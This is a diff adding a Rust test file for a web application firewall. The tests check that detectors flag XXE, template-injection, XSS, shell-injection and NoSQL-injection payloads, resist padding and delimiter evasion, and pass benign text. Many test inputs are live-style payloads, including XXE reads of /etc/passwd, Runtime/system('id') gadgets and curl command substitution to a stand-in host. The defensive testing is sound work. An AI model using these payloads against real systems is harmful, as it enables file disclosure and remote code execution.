@@ -1,0 +1,277 @@
+use haldir_core::{
+    WafConfig, WafFindingKind, WafRequestView, inspect_request, is_probeable_script_path,
+};
+use proptest::prelude::*;
+
+/// Inspects the largest prefix the policy allows, so that long inputs reach the detectors.
+fn waf() -> WafConfig {
+    WafConfig { enabled: true, inspect_post_body_bytes: 65_536, ..WafConfig::default() }
+}
+
+fn post(content_type: &str, body: &[u8]) -> Option<WafFindingKind> {
+    let req = WafRequestView {
+        method: "POST",
+        path: "/api/content",
+        query: None,
+        headers: &[("Content-Type", content_type)],
+        body: Some(body),
+        is_http10: false,
+    };
+    inspect_request(&waf(), &req).map(|f| f.kind)
+}
+
+fn xml(body: &str) -> Option<WafFindingKind> {
+    post("application/xml", body.as_bytes())
+}
+
+fn json_string(text: &str) -> Option<WafFindingKind> {
+    post("application/json", serde_json::json!({ "content": text }).to_string().as_bytes())
+}
+
+fn query(q: &str) -> Option<WafFindingKind> {
+    let req = WafRequestView {
+        method: "GET", path: "/search", query: Some(q), headers: &[], body: None, is_http10: false,
+    };
+    inspect_request(&waf(), &req).map(|f| f.kind)
+}
+
+const SVG_11: &str = r#"<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd">
+<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><path d="M0 0h10v10z"/></svg>"#;
+
+#[test]
+fn standard_document_types_are_not_xxe() {
+    assert_eq!(xml(SVG_11), None, "SVG 1.1 file");
+    let upload = format!(
+        "--b\r\nContent-Disposition: form-data; name=\"logo\"; filename=\"logo.svg\"\r\nContent-Type: image/svg+xml\r\n\r\n{SVG_11}\r\n--b--\r\n"
+    );
+    assert_eq!(post("multipart/form-data; boundary=b", upload.as_bytes()), None, "SVG 1.1 upload");
+    for page in [
+        r#"<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd"><html xmlns="http://www.w3.org/1999/xhtml"><body>Hi</body></html>"#,
+        r#"<!DOCTYPE HTML PUBLIC '-//W3C//DTD HTML 4.01//EN' 'https://www.w3.org/TR/html4/strict.dtd'><html><body>Hi</body></html>"#,
+        r#"<!DOCTYPE html><html><head><style>body{font-family:-apple-system,sans-serif}</style><link rel="stylesheet" href="https://fonts.example/css"></head><body>Hi</body></html>"#,
+        r#"<!doctype html><html><head><title>Public notices</title><link rel="icon" href="https://cdn.example/i.png"></head><body>Hi</body></html>"#,
+        // An internal subset that declares elements only, and text about the public system after it.
+        r#"<!DOCTYPE note [<!ELEMENT note (#PCDATA)>]><note>The public system is at https://example.com/</note>"#,
+    ] {
+        assert_eq!(json_string(page), None, "{page}");
+        assert_eq!(post("text/html", page.as_bytes()), None, "{page}");
+    }
+}
+
+#[test]
+fn foreign_document_types_stay_xxe() {
+    for doc in [
+        r#"<!DOCTYPE r SYSTEM "http://198.51.100.1/x.dtd"><r/>"#,
+        r#"<!DOCTYPE r PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org.evil.test/x.dtd"><r/>"#,
+        r#"<!DOCTYPE r PUBLIC "http://www.w3.org/x" "http://198.51.100.1/x.dtd"><r/>"#,
+        r#"<!DOCTYPE r PUBLIC ">" "http://198.51.100.1/x.dtd"><r/>"#,
+        r#"<!DOCTYPE r SYSTEM "http://198.51.100.1/x.dtd" [<!ELEMENT r ANY>]><r/>"#,
+        r#"<!DOCTYPE r SYSTEM "file:///etc/passwd"><r/>"#,
+        // A second document type in the text, a commented one first, or one with an open quote.
+        r#"<!--<!DOCTYPE a>--><!DOCTYPE r SYSTEM "http://198.51.100.1/x.dtd"><r/>"#,
+        r#"<!--<!DOCTYPE a [ -->  <!DOCTYPE r SYSTEM "http://198.51.100.1/x.dtd"><r/>"#,
+        r#"<!--<!DOCTYPE a " --><!DOCTYPE r SYSTEM "http://198.51.100.1/x.dtd"><r/>"#,
+        // Entities inside the subset, also after text that looks like its end.
+        r#"<!DOCTYPE r [<!ENTITY a "b">]><r>&a;</r>"#,
+        r#"<!DOCTYPE r [<!-- ]> --><!ENTITY a "b">]><r>&a;</r>"#,
+        r#"<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd" [<!ENTITY a "b">]><svg/>"#,
+    ] {
+        assert_eq!(xml(doc), Some(WafFindingKind::SyntacticXxe), "{doc}");
+    }
+}
+
+#[test]
+fn every_entity_declaration_is_examined() {
+    let pad = "x".repeat(520);
+    for doc in [
+        format!(r#"<!DOCTYPE r [<!--{pad}--><!ENTITY a "b"><!--{pad}--><!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>"#),
+        // Without the document type, so that only the entity rule can match.
+        format!(r#"<!ENTITY a "b"><!--{pad}--><!ENTITY x SYSTEM "file:///etc/passwd">"#),
+        format!(r#"<!ENTITY a "b>c"><!--{pad}--><!ENTITY % x PUBLIC "p" "x.dtd">"#),
+        format!(r#"<!ENTITY x{}SYSTEM "x.dtd">"#, " ".repeat(520)),
+        format!(r#"<r><!-- <xi:include/> {pad} --><xi:include href="file:///etc/passwd"/></r>"#),
+    ] {
+        assert_eq!(xml(&doc), Some(WafFindingKind::SyntacticXxe), "{doc}");
+    }
+    // A harmless declaration no longer borrows words from the text that follows it.
+    assert_eq!(xml(r#"<!ENTITY a "b"><p>The public system</p>"#), None);
+}
+
+#[test]
+fn padding_does_not_hide_a_payload_from_its_delimiter() {
+    let pad = "A".repeat(520);
+    for q in [
+        format!("q={{{{'{pad}' and config.__class__.__init__}}}}"),
+        format!("q=${{'{pad}'.concat(T(java.lang.Runtime).getRuntime())}}"),
+        // The closing delimiter lies beyond the inspected bytes.
+        format!("q={{{{config.__class__.__init__('{}')}}}}", "A".repeat(9_000)),
+        // An earlier opening that is text or part of a comment covers the one that runs.
+        format!("q={{{{ {pad} {{{{7*7}}}}"),
+        format!("q={{# {{% #}}{pad}{{% import 'os' as o %}}"),
+        "q={# {{ #}{{7*7}}".to_owned(),
+    ] {
+        assert_eq!(query(&q), Some(WafFindingKind::SyntacticSsti), "{q}");
+    }
+}
+
+/// Template engines skip strings and nested brackets when they look for the end of an expression.
+#[test]
+fn a_closing_delimiter_inside_an_expression_does_not_end_it() {
+    for payload in [
+        "{{'}}' and config.__class__}}",
+        "{{\"}}\" ~ cycler.__init__.__globals__}}",
+        "{{'it\\'s }}' ~ config.__class__}}",
+        "{{ {'a':{}}.__class__ }}",
+        "{% set x = '%}' ~ config.__class__ %}",
+        "{% if '%}' and config.__class__ %}x{% endif %}",
+        "${'}' + T(java.lang.Runtime).getRuntime()}",
+        "#{'}' + system('id')}",
+        "{{name}} {{'}}'|attr('x')}}",
+        // In SpEL and in raw strings of FreeMarker a backslash is an ordinary character.
+        r"#{'\' + '}' + T(java.lang.Runtime).getRuntime()}",
+        r"${'}' + '\' + '}' + T(java.lang.Runtime).getRuntime()}",
+        r#"${r"\" + "}" + "freemarker.template.utility.Execute"?new()("id")}"#,
+        // Ruby and JavaScript also have strings in backticks.
+        "#{`echo }` + system('id')}",
+        "it's {{'}}' and config.__class__}}",
+        // An earlier opening that is a comment, and one inside the string.
+        "{# {{ #}{{'}}' and config.__class__}}",
+        "{# {{ #}{{'{{}}' ~ config.__class__}}",
+        &format!("{{{{'}}}}{}' and config.__class__}}}}", "A".repeat(900)),
+    ] {
+        assert_eq!(json_string(payload), Some(WafFindingKind::SyntacticSsti), "{payload}");
+    }
+    for text in [
+        "{{ user's }} wrote about __class__ and it's fine",
+        "{{'}}'}} then __class__ in prose",
+        "{{ {'a':{}} }} then __class__ in prose",
+        "Hi {{ first_name }}, don't miss {{ offer }}: read about __init__",
+        "${don't} and __init__",
+        r"C:\{{ user's }} wrote about __class__ and it's fine",
+        "{{ name }} and `__init__` and {{ `other }}",
+        "{{ \"unclosed }} __class__ is a Python attribute",
+    ] {
+        assert_eq!(json_string(text), None, "{text}");
+    }
+    for unit in ["{{'\\'}}", "{{'}}", "{{\"}}{{'}}", "{{ { }} ", "{{ {", "${'}", "${{} "] {
+        // A gadget in front of the openings makes the detector read each of them to its end.
+        let flood = format!("__class__ {}", unit.repeat(65_000 / unit.len()));
+        for payload in ["", "{{'}}' and config.__class__}}"] {
+            let body = format!("{flood}{payload}");
+            let started = std::time::Instant::now();
+            let found = post("text/plain", body.as_bytes());
+            assert!(started.elapsed().as_secs() < 5, "{unit:?} took {:?}", started.elapsed());
+            if !payload.is_empty() {
+                assert_eq!(found, Some(WafFindingKind::SyntacticSsti), "{unit:?} hides the payload");
+            }
+        }
+    }
+}
+
+#[test]
+fn padding_does_not_hide_an_attribute_or_a_command() {
+    let q = format!("q=<img alt=\"{}\" src=x onerror=alert(1)>", "A".repeat(520));
+    assert_eq!(query(&q), Some(WafFindingKind::SyntacticXss), "{q}");
+    let q = format!("q=$(curl http://198.51.100.1/{})", "A".repeat(260));
+    assert_eq!(query(&q), Some(WafFindingKind::SyntacticShell), "{q}");
+    for open in ["q=`", "q=127.0.0.1`", "q=` ", "q=127.0.0.1` "] {
+        let q = format!("{open}curl http://198.51.100.1/{}`", "A".repeat(260));
+        assert_eq!(query(&q), Some(WafFindingKind::SyntacticShell), "{q}");
+    }
+}
+
+#[test]
+fn long_text_with_open_delimiters_is_not_a_payload() {
+    let prose = "Most people think the important part is the closing word of a post. ".repeat(12);
+    for text in [
+        format!("{{% {prose}"),
+        format!("{{% {prose} %}}"),
+        format!("{{{{ {prose}}}}}"),
+        format!("${{ 3*4 {prose}"),
+        // Markdown fences and a backtick used as an accent or a foot mark.
+        format!("```python\nvalue = compute()\n{prose}\n```"),
+        format!("La novita` Ruby {prose}"),
+        format!("size 6` find {prose}"),
+        format!("a <b {prose} on the web>"),
+    ] {
+        assert_eq!(json_string(&text), None, "{text}");
+    }
+}
+
+#[test]
+fn nosql_membership_negation_and_type_operators_are_detected() {
+    for q in [
+        "password[$in][]=x", "password[$type]=string", "password[$not][$type]=int",
+        "password[%24type]=2", "filter={\"$in\":[\"a\"]}", "filter={\"$not\":{\"a\":1}}",
+        "password[$ne]=x",
+    ] {
+        assert_eq!(query(q), Some(WafFindingKind::SyntacticNosqli), "{q}");
+    }
+    assert_eq!(
+        post("application/json", br#"{"user":"admin","password":{"$in":["a","b"]}}"#),
+        Some(WafFindingKind::SyntacticNosqli)
+    );
+    // `$type` is an ordinary key in .NET type names and in the AT Protocol.
+    for body in [
+        r#"{"$type":"MyApp.Order, MyApp","id":1}"#,
+        r#"{"$type":"app.bsky.feed.post","text":"hello"}"#,
+    ] {
+        assert_eq!(post("application/json", body.as_bytes()), None, "{body}");
+        assert_eq!(query(&format!("data={body}")), None, "{body}");
+    }
+    for q in ["price[in]=1", "tags[]=in", "a[type]=b", "note=costs $in total", "q[$typeahead]=x"] {
+        assert_eq!(query(q), None, "{q}");
+    }
+}
+
+#[test]
+fn nosql_detection_survives_repeated_brackets_and_operators() {
+    let brackets = "[".repeat(8_000);
+    assert_eq!(query(&format!("${brackets}=x")), None);
+    assert_eq!(query(&format!("a{brackets}$ne]=x")), Some(WafFindingKind::SyntacticNosqli));
+    assert_eq!(query(&format!("a{}[$ne]=x", "[]".repeat(3_000))), Some(WafFindingKind::SyntacticNosqli));
+
+    let blanks = " ".repeat(32_000);
+    let bare = format!("{{{}{blanks}", "$ne".repeat(8_000));
+    let quoted = format!("{{{}{blanks}", "\"$ne\"".repeat(6_000));
+    for (text, found) in [(&bare, None), (&quoted, None)] {
+        assert_eq!(post("text/plain", text.as_bytes()), found);
+    }
+    for tail in [r#" "$ne" : 1}"#, " $ne : 1}"] {
+        let text = format!("{bare}{tail}");
+        assert_eq!(post("text/plain", text.as_bytes()), Some(WafFindingKind::SyntacticNosqli), "{tail}");
+    }
+}
+
+#[test]
+fn wordpress_editor_script_is_not_a_script_probe() {
+    assert!(!is_probeable_script_path("/wp-includes/js/tinymce/wp-tinymce.php?c=1&ver=49110", None));
+    assert!(is_probeable_script_path("/wp-includes/js/tinymce/loader.php", None));
+}
+
+proptest! {
+    #![proptest_config(ProptestConfig::with_cases(1024))]
+
+    /// Whatever harmless markup comes first, an external entity or document type is reported.
+    #[test]
+    fn external_declarations_are_found_behind_any_harmless_prefix(
+        prefix in prop::collection::vec(
+            prop::sample::select(vec![
+                "<!--", "-->", "<!DOCTYPE a>", "<!DOCTYPE a [", "]>", "<!ENTITY a \"b\">", "<r>", "'", "\"",
+                ">", " ", "x", "<!ELEMENT r ANY>", "<!doctype", "<!entity",
+            ]),
+            0..12,
+        ),
+        pad in 0usize..700,
+        entity in any::<bool>(),
+    ) {
+        let payload = if entity {
+            r#"<!ENTITY x SYSTEM "file:///etc/passwd">"#
+        } else {
+            r#"<!DOCTYPE r SYSTEM "http://198.51.100.1/x.dtd">"#
+        };
+        let doc = format!("<r>{}{}{payload}", prefix.concat(), "y".repeat(pad));
+        prop_assert_eq!(xml(&doc), Some(WafFindingKind::SyntacticXxe), "{}", doc);
+    }
+}
